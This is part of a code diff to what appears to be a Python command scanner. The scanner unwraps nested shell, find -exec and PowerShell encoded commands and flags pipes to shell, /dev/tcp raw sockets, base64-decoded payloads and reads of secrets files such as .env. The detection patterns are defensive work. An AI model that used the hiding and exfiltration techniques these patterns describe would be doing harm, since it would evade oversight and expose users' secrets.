-        if prog in _POSIX_SHELLS and not windows:
-            at = next((i for i, a in enumerate(args) if re.fullmatch(r"-[a-z]*c", a)), None)
-            if at is not None and at + 1 < len(args):
-                nested.append((args[at + 1], prog))
+        if (prog in _POSIX_SHELLS or prog in ("su", "script")) and not windows:
+            at = next((i for i, a in enumerate(args) if re.fullmatch(r"-[a-zA-Z]*c[a-zA-Z]*|--command", a)), None)
+            if at is not None and at + 1 < len(args):           # bash -c, bash -lc, bash -cl, su -c, script -qc
+                nested.append((args[at + 1], prog if prog in _POSIX_SHELLS else "bash"))
+            if "<<<" in seg[:-1]:                               # bash <<< 'commands'
+                nested.append((seg[seg.index("<<<") + 1], prog if prog in _POSIX_SHELLS else "bash"))
         elif prog in _POSIX_SHELLS:
-            at = next((i for i, a in enumerate(low) if re.fullmatch(r"-[a-z]*c", a)), None)
+            at = next((i for i, a in enumerate(low) if re.fullmatch(r"-[a-z]*c[a-z]*", a)), None)
             if at is not None and at + 1 < len(args):
                 nested.append((" ".join(args[at + 1:]), "bash"))
+        if prog == "find":                                      # find . -exec sh -c '...' \;
+            at = next((i for i, a in enumerate(args) if a in ("-exec", "-execdir", "-ok", "-okdir")), None)
+            if at is not None and at + 1 < len(args):
+                nested.append((" ".join(shlex.quote(a) for a in args[at + 1:]), shell))
+        if prog in ("start-process", "saps") and args:          # Start-Process powershell -ArgumentList '-c', '...'
+            nested.append((" ".join(a for a in args if not _flag([a], "argumentlist", 1)), "powershell"))
         if prog in _POWERSHELL:
             for i, a in enumerate(low):
-                if (a in ("-e", "-ec") or a.startswith("-en")) and i + 1 < len(args):
-                    nested.append((_decode(args[i + 1], "utf-16-le"), "powershell"))
+                key, _, attached = ("-" + a[1:] if a[:1] == "/" else a).partition(":")    # /enc, -EncodedCommand:...
+                value = args[i].partition(":")[2] if attached else args[i + 1] if i + 1 < len(args) else ""
+                if (key in ("-e", "-ec") or key.startswith("-en")) and value:
+                    for encoding in ("utf-16-le", "utf-8"):    # PowerShell reads UTF-16. ASCII read so is still text
+                        nested.append((_decode(value, encoding).lstrip("\ufeff"), "powershell"))
                     break
-                if a in ("-c", "-command") or (a.startswith("-co") and "command".startswith(a[1:])):
-                    nested.append((" ".join(args[i + 1:]), "powershell"))
+                if key in ("-c", "-command") or (key.startswith("-co") and "command".startswith(key[1:])):
+                    nested.append((" ".join(([value] if attached else []) + args[i + 1:]), "powershell"))
                     break
             else:
                 script = [a for i, a in enumerate(args) if not a.startswith("-") and not a.lower().endswith(".ps1")
@@ -824,7 +1058,7 @@ def _read(facts: CommandFacts, command: str, shell: str, windows: bool, remotes:
         if prog in _CODE_RUNNERS:
             facts.tokens.extend(q for a in args for q in _QUOTED.findall(a))   # python3 -c "open('.env')"
         # Code on standard input: python3 - <<'PY' ... PY
-        interpreter = interpreter or (prog in _CODE_RUNNERS and ("-" in args or "<<" in seg or piped))
+        interpreter = interpreter or (prog in _CODE_RUNNERS and ("-" in args or "<<" in seg or "<<<" in seg or piped))
 
         # Sends
         seg_hosts = [h for h in (host_of(u) for w in seg for u in URL.findall(w)) if h]
@@ -933,15 +1167,27 @@ def _read(facts: CommandFacts, command: str, shell: str, windows: bool, remotes:
         facts.sends.append("raw socket through /dev/tcp")
 
     # Open up what the command wraps, and read it the same way
-    if _depth < _MAX_NESTING:
-        for m in _SUBSTITUTION.finditer(command):
-            nested.append((m.group(1) or m.group(2) or "", shell))
-        if not windows:
-            nested.extend((inner, shell) for inner in _BACKTICKS.findall(command))
-            nested.extend((_decode(b64, "utf-8"), "bash") for b64 in _BASE64_TO_SHELL.findall(command))
-        # Every one is read: a limit on their number would let harmless ones hide the next. Each text is read once.
-        for text, inner_shell in dict.fromkeys((t, s) for t, s in nested if t.strip() and t != command):
-            _merge(facts, analyse(text, inner_shell, {**known_remotes, **facts.remotes}, _depth + 1))
+    nested.extend((inner, shell) for inner in _substitutions(command, backticks=not windows))
+    decoded: list[tuple[str, str]] = []                 # what base64 held is shorter than what held it
+    if not windows:
+        decoded.extend((_decode(b64, "utf-8"), "bash") for b64 in _BASE64_TO_SHELL.findall(command))
+    # Every one is read: a limit on their number would let harmless ones hide the next. Each text is read once.
+    inner_facts: list[CommandFacts] = []
+    flat: list[str] = []
+    passed = {**known_remotes, **facts.remotes}
+    for text, inner_shell in dict.fromkeys((t, s) for t, s in nested + decoded if t.strip() and t != command):
+        if _depth > _MAX_NESTING:
+            continue                                    # this is the flat reading itself: it opens nothing
+        if _depth == _MAX_NESTING or room[0] < len(text):
+            flat.append(text)                           # too deep or too long to follow: never silent, read flat
+            continue
+        room[0] -= len(text)
+        inner_facts.append(analyse(text, inner_shell, passed, _depth + 1, windows if both else None, room))
+    if flat:
+        inner = CommandFacts()
+        _read(inner, _flat(" ; ".join(flat), windows), shell, windows, passed, _MAX_NESTING + 1, room)
+        inner_facts.append(inner)
+    _merge(facts, *inner_facts)
 
 
 def _url_carries(command: str) -> bool:
@@ -963,15 +1209,19 @@ def _url_carries(command: str) -> bool:
     return False
 
 
-def _merge(facts: CommandFacts, inner: CommandFacts) -> None:
-    facts.pipe_to_shell = facts.pipe_to_shell or inner.pipe_to_shell
-    facts.dumps_env = facts.dumps_env or inner.dumps_env
-    facts.remotes.update(inner.remotes)
-    facts.texts.extend(inner.texts)
+def _merge(facts: CommandFacts, *inners: CommandFacts) -> None:
+    """Add what inner commands do to what the command does. All at once: with a set built for each one, a command
+    of 48,000 substitutions took over a minute."""
     for name in ("programs", "hosts", "sends", "send_hosts", "destructive", "tokens", "written"):
         mine = getattr(facts, name)
         have = set(mine)                    # a set: a command of 40,000 words is merged in one pass, not in 40,000
-        for x in getattr(inner, name):
-            if x not in have:
-                have.add(x)
-                mine.append(x)
+        for inner in inners:
+            for x in getattr(inner, name):
+                if x not in have:
+                    have.add(x)
+                    mine.append(x)
+    for inner in inners:
+        facts.pipe_to_shell = facts.pipe_to_shell or inner.pipe_to_shell
+        facts.dumps_env = facts.dumps_env or inner.dumps_env
+        facts.remotes.update(inner.remotes)
+        facts.texts.extend(inner.texts)
